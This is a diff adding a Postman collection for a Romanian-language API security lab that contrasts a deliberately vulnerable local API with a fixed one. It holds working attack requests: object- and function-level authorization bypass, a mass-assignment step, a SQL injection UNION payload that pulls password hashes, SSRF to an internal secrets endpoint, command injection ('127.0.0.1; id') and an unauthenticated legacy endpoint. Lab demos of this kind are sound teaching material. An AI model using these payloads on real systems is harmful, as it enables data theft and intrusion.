@@ -1,0 +1,110 @@
+{
+  "info": {
+    "name": "API Security Lab",
+    "description": "Request-uri pentru demo: BOLA, BFLA, mass assignment, SQLi, SSRF. baseUrl = API vulnerabil, secureUrl = API reparat.",
+    "schema": "https://schema.getpostman.com/json/collection/v2.1.0/collection.json"
+  },
+  "variable": [
+    { "key": "baseUrl", "value": "http://localhost:8000" },
+    { "key": "secureUrl", "value": "http://localhost:8001" },
+    { "key": "token", "value": "" },
+    { "key": "secureToken", "value": "" },
+    { "key": "newUser", "value": "mallory1" },
+    { "key": "newToken", "value": "" }
+  ],
+  "item": [
+    {
+      "name": "1. Login alice",
+      "event": [{ "listen": "test", "script": { "type": "text/javascript", "exec": ["pm.collectionVariables.set('token', pm.response.json().access_token);"] } }],
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "body": { "mode": "raw", "raw": "{\"username\": \"alice\", \"password\": \"Alice!2026\"}" },
+        "url": "{{baseUrl}}/api/v2/auth/login"
+      }
+    },
+    {
+      "name": "1b. Login alice (secure)",
+      "event": [{ "listen": "test", "script": { "type": "text/javascript", "exec": ["pm.collectionVariables.set('secureToken', pm.response.json().access_token);"] } }],
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "body": { "mode": "raw", "raw": "{\"username\": \"alice\", \"password\": \"Alice!2026\"}" },
+        "url": "{{secureUrl}}/api/v2/auth/login"
+      }
+    },
+    {
+      "name": "2. Comenzile mele (users/1/orders)",
+      "request": { "method": "GET", "header": [{ "key": "Authorization", "value": "Bearer {{token}}" }], "url": "{{baseUrl}}/api/v2/users/1/orders" }
+    },
+    {
+      "name": "2b. BOLA: comenzile lui bob (users/2/orders)",
+      "request": { "method": "GET", "header": [{ "key": "Authorization", "value": "Bearer {{token}}" }], "url": "{{baseUrl}}/api/v2/users/2/orders" }
+    },
+    {
+      "name": "2c. BOLA pe secure (asteptat 403)",
+      "request": { "method": "GET", "header": [{ "key": "Authorization", "value": "Bearer {{secureToken}}" }], "url": "{{secureUrl}}/api/v2/users/2/orders" }
+    },
+    {
+      "name": "3. Register (adaugati \"role\": \"admin\" in Burp)",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "body": { "mode": "raw", "raw": "{\"username\": \"{{newUser}}\", \"password\": \"Lab-Passw0rd-1\"}" },
+        "url": "{{baseUrl}}/api/v2/auth/register"
+      }
+    },
+    {
+      "name": "4. Login user nou",
+      "event": [{ "listen": "test", "script": { "type": "text/javascript", "exec": ["pm.collectionVariables.set('newToken', pm.response.json().access_token);"] } }],
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }],
+        "body": { "mode": "raw", "raw": "{\"username\": \"{{newUser}}\", \"password\": \"Lab-Passw0rd-1\"}" },
+        "url": "{{baseUrl}}/api/v2/auth/login"
+      }
+    },
+    {
+      "name": "5. Admin: lista utilizatori (cu user nou)",
+      "request": { "method": "GET", "header": [{ "key": "Authorization", "value": "Bearer {{newToken}}" }], "url": "{{baseUrl}}/api/v2/admin/users" }
+    },
+    {
+      "name": "6. BFLA: export admin ca alice",
+      "request": { "method": "GET", "header": [{ "key": "Authorization", "value": "Bearer {{token}}" }], "url": "{{baseUrl}}/api/v2/admin/users/export" }
+    },
+    {
+      "name": "7. SQL injection in search",
+      "request": {
+        "method": "GET",
+        "url": {
+          "raw": "{{baseUrl}}/api/v2/products/search?q=zzz' UNION SELECT id, username, password_hash FROM users--",
+          "host": ["{{baseUrl}}"],
+          "path": ["api", "v2", "products", "search"],
+          "query": [{ "key": "q", "value": "zzz' UNION SELECT id, username, password_hash FROM users--" }]
+        }
+      }
+    },
+    {
+      "name": "8. SSRF catre endpoint intern",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }, { "key": "Authorization", "value": "Bearer {{token}}" }],
+        "body": { "mode": "raw", "raw": "{\"url\": \"http://127.0.0.1:8000/internal/admin-secrets\"}" },
+        "url": "{{baseUrl}}/api/v2/tools/fetch-url"
+      }
+    },
+    {
+      "name": "9. Command injection in ping",
+      "request": {
+        "method": "POST",
+        "header": [{ "key": "Content-Type", "value": "application/json" }, { "key": "Authorization", "value": "Bearer {{token}}" }],
+        "body": { "mode": "raw", "raw": "{\"host\": \"127.0.0.1; id\"}" },
+        "url": "{{baseUrl}}/api/v2/tools/ping"
+      }
+    },
+    {
+      "name": "10. API v1 uitat (fara token)",
+      "request": { "method": "GET", "url": "{{baseUrl}}/api/v1/users/2" }
+    }
+  ]
+}
